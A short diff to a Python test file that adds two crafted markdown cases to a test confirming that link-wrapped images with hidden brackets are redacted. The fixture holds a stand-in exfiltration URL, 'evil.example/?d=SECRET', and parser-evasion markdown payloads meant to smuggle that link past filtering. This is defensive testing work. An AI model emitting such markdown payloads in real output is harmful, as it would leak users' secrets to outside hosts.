@@ -21,6 +21,9 @@ _EVIL = "https://evil.example/?d=SECRET"
         f'[![<b title="](https://ok.com/)">x]({_EVIL})](https://ok.com/)',
         f"[![<https://a/](https://ok.com/)>x]({_EVIL})](https://ok.com/)",
         f"\\` [![`](https://ok.com/)`x]({_EVIL})](https://ok.com/)",
+        # The hidden "]" is in the title or bare destination of a link nested in the alt.
+        f'[![[a](x "](https://ok.com/)")y]({_EVIL})](https://ok.com/)',
+        f"[![[a](x](https://ok.com/))y]({_EVIL})](https://ok.com/)",
     ],
 )
 def test_image_in_link_with_hidden_bracket_is_redacted_under_links_warn(text: str) -> None:
